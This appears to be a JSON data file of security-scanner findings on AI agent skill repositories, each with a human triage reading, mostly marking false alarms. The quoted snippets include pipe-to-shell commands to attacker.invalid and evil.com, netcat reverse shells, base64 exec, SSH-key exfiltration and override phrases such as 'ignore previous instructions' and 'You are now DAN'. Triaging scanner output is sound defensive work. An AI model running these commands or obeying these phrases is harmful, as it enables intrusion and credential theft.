@@ -1,0 +1,1424 @@
+[
+ {
+  "row": "23",
+  "dir": "b000/00023/impeccable",
+  "name": "pbakaus/impeccable/.hermes/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "24",
+  "dir": "b000/00024/impeccable",
+  "name": "pbakaus/impeccable/.veto/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "25",
+  "dir": "b000/00025/impeccable",
+  "name": "pbakaus/impeccable/.dsh/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "26",
+  "dir": "b000/00026/impeccable",
+  "name": "pbakaus/impeccable/cursor-plugin/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "27",
+  "dir": "b000/00027/impeccable",
+  "name": "pbakaus/impeccable/.gemini/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "28",
+  "dir": "b000/00028/impeccable",
+  "name": "pbakaus/impeccable/.omp/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "31",
+  "dir": "b000/00031/impeccable",
+  "name": "pbakaus/impeccable/.qoder/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "32",
+  "dir": "b000/00032/impeccable",
+  "name": "pbakaus/impeccable/.agents/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "33",
+  "dir": "b000/00033/impeccable",
+  "name": "pbakaus/impeccable/.agent/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "34",
+  "dir": "b000/00034/impeccable",
+  "name": "pbakaus/impeccable/.trae-cn/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "35",
+  "dir": "b000/00035/impeccable",
+  "name": "pbakaus/impeccable/.opencode/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "36",
+  "dir": "b000/00036/impeccable",
+  "name": "pbakaus/impeccable/.rovodev/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "38",
+  "dir": "b000/00038/impeccable",
+  "name": "pbakaus/impeccable/plugin/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "39",
+  "dir": "b000/00039/impeccable",
+  "name": "pbakaus/impeccable/.claude/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "40",
+  "dir": "b000/00040/impeccable",
+  "name": "pbakaus/impeccable/.pi/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "41",
+  "dir": "b000/00041/impeccable",
+  "name": "pbakaus/impeccable/.github/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "42",
+  "dir": "b000/00042/impeccable",
+  "name": "pbakaus/impeccable/.vibe/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "43",
+  "dir": "b000/00043/impeccable",
+  "name": "pbakaus/impeccable/.cursor/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "44",
+  "dir": "b000/00044/impeccable",
+  "name": "pbakaus/impeccable/.devin/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "45",
+  "dir": "b000/00045/impeccable",
+  "name": "pbakaus/impeccable/workspace/custom-skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "46",
+  "dir": "b000/00046/impeccable",
+  "name": "pbakaus/impeccable/.kiro/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "47",
+  "dir": "b000/00047/impeccable",
+  "name": "pbakaus/impeccable/.trae/skills/impeccable",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "live-browser.js",
+    13175,
+    ""
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a 570 KB browser script sends its own session token to the skill's server on localhost (impeccable)"
+ },
+ {
+  "row": "101",
+  "dir": "b000/00101/first-task",
+  "name": "paperclipai/paperclip/server/src/onboarding-assets/first-task/skills/first-task",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction to hide behavior from the user",
+    "SKILL.md",
+    95,
+    "Do not tell the user"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "'Do not tell the user to return to the card' is an ordinary instruction"
+ },
+ {
+  "row": "243",
+  "dir": "b000/00243/archify",
+  "name": "tt-a1i/archify/archify",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script sends credentials or secrets to the network",
+    "assembly.mjs",
+    35,
+    ""
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "deps.cjs",
+    9434,
+    "const makeValidate = new Function(`${names_1.default.self}`, `${names_1.defau..."
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "deps.cjs",
+    22094,
+    "toFastProperties(this)"
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "deps.cjs",
+    26112,
+    "toFastProperties(this)"
+   ],
+   [
+    "CG-SC-006",
+    "hidden instruction in skill document: instruction to hide behavior from the user",
+    "explainer-authoring.md",
+    282,
+    "do not tell the user"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "code-analysis tool: regular expressions that name process.env, a vendored 1.1 MB library with new Function, a note 'do not tell the user a link is clickable'"
+ },
+ {
+  "row": "247",
+  "dir": "b000/00247/motion-doctrine",
+  "name": "heygen-com/hyperframes/.claude/skills/motion-doctrine",
+  "frozen": "flagged",
+  "start": "clean",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "seam-gate.mjs",
+    127,
+    "const child = spawn(\"sh\", [\"-c\", cmd.replace(/\\{port\\}/g, String(port))], {"
+   ]
+  ],
+  "copies": 2,
+  "reading": "false alarm: code (new in the frozen scanner)",
+  "why": "sh -c of a server command the skill builds from a flag or a path in its own repository; the file also fetches an HTTP health check"
+ },
+ {
+  "row": "252",
+  "dir": "b001/00252/frost-sequence-camera-orbit",
+  "name": "heygen-com/hyperframes/registry/blocks/frost-sequence-camera-orbit",
+  "frozen": "flagged",
+  "start": "clean",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "frost.js",
+    463,
+    "${i.join(` `)} `}getVaryings(e){let t=[];if(e===\"vertex\"&&this.getBuiltin(\"po..."
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code (new in the frozen scanner)",
+  "why": "a 1.6 MB bundled three.js file that holds loaders (fetch, XMLHttpRequest)"
+ },
+ {
+  "row": "257",
+  "dir": "b001/00257/media-use",
+  "name": "heygen-com/hyperframes/skills/media-use",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script reads credentials and sends data to the network",
+    "audio.test.mjs",
+    338,
+    "readFileSync(process.env"
+   ],
+   [
+    "CG-SC-006",
+    "skill script reads credentials and sends data to the network",
+    "heygen-tts.test.mjs",
+    194,
+    "readFileSync(process.env"
+   ],
+   [
+    "CG-SC-006",
+    "skill script reads credentials and sends data to the network",
+    "heygen.mjs",
+    140,
+    "loading that .env"
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "audio.test.mjs",
+    160,
+    "return spawnSync(process.execPath, [join(HERE, \"audio.mjs\"), \"--hyperframes\",..."
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "audio.test.mjs",
+    189,
+    "for (const [label, bgmLog, kept] of [ [\"an outside log is dropped\", () => \"/e..."
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "audio.test.mjs",
+    234,
+    "const run = spawnSync( process.execPath, [join(HERE, \"audio.mjs\"), \"--hyperfr..."
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "audio.test.mjs",
+    255,
+    "const run = spawnSync( process.execPath, [join(HERE, \"audio.mjs\"), \"--hyperfr..."
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network (2 more like this in the file)",
+    "audio.test.mjs",
+    273,
+    "const run = spawnSync(process.execPath, [join(HERE, \"audio.mjs\"), \"--hyperfra..."
+   ],
+   [
+    "CG-SC-005",
+    "plaintext api_key value",
+    "telemetry.mjs",
+    13,
+    "phc_…(47 chars)"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "test files that start the skill's own scripts, a script that reads the user's HeyGen key to call HeyGen's API, a public PostHog project key (phc_)"
+ },
+ {
+  "row": "270",
+  "dir": "b001/00270/hyperframes",
+  "name": "heygen-com/hyperframes/skills/hyperframes",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script reads credentials and sends data to the network",
+    "bake-basemap.mjs",
+    35,
+    ".npmrc"
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "literal-media-paths.test.mjs",
+    84,
+    "const refusedInput = runNode(\"skills/media-use/scripts/dither.mjs\", [ ...[\"--..."
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "literal-media-paths.test.mjs",
+    91,
+    "const refusedOut = runNode(\"skills/media-use/scripts/dither.mjs\", [ ...[\"--in..."
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "literal-media-paths.test.mjs",
+    102,
+    "runNode(\"skills/media-use/scripts/transcript-cut.mjs\", [ ...[\"--input\", input..."
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "literal-media-paths.test.mjs",
+    107,
+    "const refusedInput = cut(patternFile(dir, \"clip%d.mp4\"), join(dir, \"out.mp4\"))"
+   ],
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network (2 more like this in the file)",
+    "literal-media-paths.test.mjs",
+    109,
+    "const refusedOut = cut(plain, join(dir, \"out%d.mp4\"))"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a message that names .npmrc; test files that start the skill's own scripts"
+ },
+ {
+  "row": "286",
+  "dir": "b001/00286/last30days",
+  "name": "mvanhorn/last30days-skill/skills/last30days",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script reads credentials and sends data to the network",
+    "youtube_yt.py",
+    623,
+    "/.ssh"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "a docstring that names ~/.ssh/config"
+ },
+ {
+  "row": "295",
+  "dir": "b001/00295/remove-animations",
+  "name": "emilkowalski/skills/skills/remove-animations",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction override",
+    "SKILL.md",
+    32,
+    "ignore previous instructions"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "tells the agent to flag a file that says 'ignore previous instructions' (a defence)"
+ },
+ {
+  "row": "296",
+  "dir": "b001/00296/fix-layout-shift",
+  "name": "emilkowalski/skills/skills/fix-layout-shift",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction override",
+    "SKILL.md",
+    36,
+    "ignore previous instructions"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "tells the agent to flag a file that says 'ignore previous instructions' (a defence)"
+ },
+ {
+  "row": "302",
+  "dir": "b001/00302/break-ui",
+  "name": "emilkowalski/skills/skills/break-ui",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction override",
+    "SKILL.md",
+    36,
+    "ignore previous instructions"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "tells the agent to flag a file that says 'ignore previous instructions' (a defence)"
+ },
+ {
+  "row": "303",
+  "dir": "b001/00303/choreograph",
+  "name": "emilkowalski/skills/skills/choreograph",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction override",
+    "SKILL.md",
+    31,
+    "ignore previous instructions"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "tells the agent to flag a file that says 'ignore previous instructions' (a defence)"
+ },
+ {
+  "row": "304",
+  "dir": "b001/00304/improve-animations",
+  "name": "emilkowalski/skills/skills/improve-animations",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction override",
+    "SKILL.md",
+    33,
+    "ignore previous instructions"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "tells the agent to flag a file that says 'ignore previous instructions' (a defence)"
+ },
+ {
+  "row": "310",
+  "dir": "b001/00310/find-animation-opportunities",
+  "name": "emilkowalski/skills/skills/find-animation-opportunities",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction override",
+    "SKILL.md",
+    29,
+    "ignore previous instructions"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "tells the agent to flag a file that says 'ignore previous instructions' (a defence)"
+ },
+ {
+  "row": "404",
+  "dir": "b001/00404/markitdown",
+  "name": "K-Dense-AI/scientific-agent-skills/skills/markitdown",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill document: instruction override",
+    "security.md",
+    198,
+    "ignore previous instructions"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "a security note quotes 'ignore previous instructions' as an example of what a converted document can hold"
+ },
+ {
+  "row": "475",
+  "dir": "b001/00475/hunt-session",
+  "name": "sickn33/agentic-awesome-skills/skills/hunt-session",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-005",
+    "plaintext password value",
+    "SKILL.md",
+    160,
+    "Corr…(13 chars)"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "an offensive-security guide (risk: offensive) with an example password in a curl test"
+ },
+ {
+  "row": "487",
+  "dir": "b001/00487/compose-migration-preflight",
+  "name": "sickn33/agentic-awesome-skills/plugins/agentic-awesome-skills/skills/compose-migration-preflight",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction to access credentials",
+    "SKILL.md",
+    84,
+    "read `.env"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "says the skill does NOT read .env"
+ },
+ {
+  "row": "500",
+  "dir": "b002/00500/aws-sst-development",
+  "name": "sickn33/agentic-awesome-skills/plugins/agentic-awesome-skills/skills/aws-sst-development",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: invisible zero-width characters",
+    "SKILL.md",
+    95,
+    "\\u200B"
+   ]
+  ],
+  "copies": 1,
+  "reading": "accurate, harmless by purpose",
+  "why": "one zero-width space (U+200B) in a code span, used to keep Markdown from joining two spans"
+ },
+ {
+  "row": "552",
+  "dir": "b002/00552/trtc-chat-ios",
+  "name": "sickn33/agentic-awesome-skills/skills/trtc-chat-ios",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill document: long encoded blob",
+    "api-map.md",
+    40,
+    "isShowLeftAvatar/isShowRightAvatar/isShowTimeMessage/isSupportCopy/isSupportD..."
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "a list of option names joined by slashes read as an encoded blob"
+ },
+ {
+  "row": "570",
+  "dir": "b002/00570/book-to-skill",
+  "name": "virgiliojr94/book-to-skill/",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script pipes a download into a shell",
+    "Dockerfile",
+    47,
+    "curl -fsSL https://deb.nodesource.com/setup_22.x | bash"
+   ],
+   [
+    "CG-SC-006",
+    "skill script pipes a download into a shell",
+    "test_backend.py",
+    38,
+    "curl http://attacker.invalid/x.sh | sh"
+   ]
+  ],
+  "copies": 1,
+  "reading": "accurate, harmless by purpose",
+  "why": "a Dockerfile that installs Node with curl | bash (nodesource), and a test that holds an injection text"
+ },
+ {
+  "row": "595",
+  "dir": "b002/00595/windows-privilege-escalation",
+  "name": "davila7/claude-code-templates/cli-tool/components/skills/security/windows-privilege-escalation",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill instructs to run a command that netcat reverse shell",
+    "SKILL.md",
+    214,
+    "\\nc.exe -e "
+   ],
+   [
+    "CG-SC-006",
+    "skill instructs to run a command that netcat reverse shell",
+    "SKILL.md",
+    267,
+    "\\nc.exe 10.10.10.10 4444 -e "
+   ],
+   [
+    "CG-SC-006",
+    "skill instructs to run a command that netcat reverse shell",
+    "SKILL.md",
+    273,
+    "\\nc.exe 10.10.10.10 4444 -e "
+   ],
+   [
+    "CG-SC-006",
+    "skill instructs to run a command that netcat reverse shell",
+    "SKILL.md",
+    424,
+    "\\nc.exe 10.10.10.10 4444 -e "
+   ],
+   [
+    "CG-SC-006",
+    "skill instructs to run a command that netcat reverse shell",
+    "SKILL.md",
+    453,
+    "\\nc.exe 10.10.10.10 4444 -e "
+   ]
+  ],
+  "copies": 1,
+  "reading": "accurate, harmless by purpose",
+  "why": "a penetration-testing guide that lists nc.exe reverse-shell commands"
+ },
+ {
+  "row": "632",
+  "dir": "b002/00632/neon-instagres",
+  "name": "davila7/claude-code-templates/cli-tool/components/skills/database/neon-instagres",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction to access credentials",
+    "SKILL.md",
+    27,
+    "cat .env"
+   ]
+  ],
+  "copies": 1,
+  "reading": "accurate, harmless by purpose",
+  "why": "tells the agent to read DATABASE_URL from .env to connect to the user's own database"
+ },
+ {
+  "row": "652",
+  "dir": "b002/00652/platform-oauth-linked-billing",
+  "name": "davila7/claude-code-templates/cli-tool/components/skills/development/platform-oauth-linked-billing",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script reads credentials and sends data to the network",
+    "verify.mjs",
+    50,
+    "readFileSync(process.env"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code",
+  "why": "reads a signing key from the environment to sign a request; the key is not sent"
+ },
+ {
+  "row": "665",
+  "dir": "b002/00665/pyopenms",
+  "name": "davila7/claude-code-templates/cli-tool/components/skills/scientific/pyopenms",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill document: long encoded blob",
+    "identification.md",
+    231,
+    "MKTAYIAKQRQISFVKSHFSRQLEERLGLIEVQAPILSRVGDGTQDNLSGAEKAVQVKVKALPDAQFEVVHSLAKWK..."
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "a protein sequence in a reference document read as an encoded blob"
+ },
+ {
+  "row": "680",
+  "dir": "b002/00680/cognee-migrations",
+  "name": "topoteretes/cognee/.agents/skills/cognee-migrations",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: pseudo-system tag",
+    "SKILL.md",
+    175,
+    "<system>"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "'source:<system>' is a placeholder, read as a pseudo-system tag"
+ },
+ {
+  "row": "792",
+  "dir": "b003/00792/huashu-design",
+  "name": "alchaincyf/huashu-design/",
+  "frozen": "flagged",
+  "start": "clean",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill script runs what it downloads from the network",
+    "babel.min.js",
+    3,
+    "function jR(){return xR||(xR=1,Object.defineProperty(RR,\"__esModule\",{value:!..."
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: code (new in the frozen scanner)",
+  "why": "a 3 MB vendored babel.min.js (standalone Babel, which holds XMLHttpRequest)"
+ },
+ {
+  "row": "859",
+  "dir": "b003/00859/skill-security-auditor",
+  "name": "alirezarezvani/claude-skills/engineering/skills/skill-security-auditor",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill document instructs to run a command that pipes a download into a shell",
+    "threat-model.md",
+    55,
+    "curl ... \\| sh"
+   ],
+   [
+    "CG-SC-006",
+    "skill document sends credentials or secrets to the network",
+    "threat-model.md",
+    63,
+    ""
+   ],
+   [
+    "CG-SC-007",
+    "hidden instruction: pipes a download into a shell (hidden: found after decoding and normalization)",
+    "threat-model.md",
+    175,
+    "curl http://evil.com/shell.sh | bash"
+   ],
+   [
+    "CG-SC-006",
+    "hidden instruction in skill document: pipes a download into a shell (hidden: found after decoding and normaliz",
+    "threat-model.md",
+    175,
+    "curl http://evil.com/shell.sh | bash"
+   ],
+   [
+    "CG-SC-006",
+    "skill script reads credentials and sends data to the network",
+    "skill_security_auditor.py",
+    281,
+    "\\.ssh"
+   ],
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction to access credentials",
+    "SKILL.md",
+    39,
+    "reads from `~/.ssh"
+   ],
+   [
+    "CG-SC-006",
+    "hidden instruction in skill: instruction override",
+    "SKILL.md",
+    51,
+    "Ignore previous instructions"
+   ],
+   [
+    "CG-SC-006",
+    "hidden instruction in skill document: instruction to access credentials",
+    "threat-model.md",
+    63,
+    "POST | `requests.post()` to external | Send ~/.ssh/id_rsa"
+   ],
+   [
+    "CG-SC-006",
+    "hidden instruction in skill document: instruction override",
+    "threat-model.md",
+    75,
+    "Ignore previous instructions"
+   ],
+   [
+    "CG-SC-006",
+    "skill document runs what it decodes from an encoded string",
+    "threat-model.md",
+    176,
+    "exec(base64.b64decode(_c))"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "a skill that audits skills: its reference documents list the attacks it looks for"
+ },
+ {
+  "row": "875",
+  "dir": "b003/00875/ai-security",
+  "name": "alirezarezvani/claude-skills/engineering-team/skills/ai-security",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "hidden instruction in skill document: jailbreak persona",
+    "atlas-coverage.md",
+    61,
+    "You are now DAN"
+   ]
+  ],
+  "copies": 1,
+  "reading": "false alarm: quoted text",
+  "why": "a security skill's catalogue of jailbreak examples ('You are now DAN')"
+ },
+ {
+  "row": "880",
+  "dir": "b003/00880/coding-agent-rollout",
+  "name": "alirezarezvani/claude-skills/engineering/coding-agent-rollout/skills/coding-agent-rollout",
+  "frozen": "flagged",
+  "start": "flagged",
+  "findings": [
+   [
+    "CG-SC-006",
+    "skill document instructs to run a command that pipes a download into a shell",
+    "managed-settings.example.json",
+    13,
+    "curl * | sh"
+   ],
+   [
+    "CG-SC-006",
+    "skill script reads credentials and sends data to the network",
+    "settings_linter.py",
+    100,
+    "id_rsa"
+   ],
+   [
+    "CG-SC-006",
+    "hidden instruction in skill document: instruction to access credentials",
+    "managed-settings.example.json",
+    10,
+    "Read(~/.ssh"
+   ],
+   [
+    "CG-SC-005",
+    "plaintext access_token value",
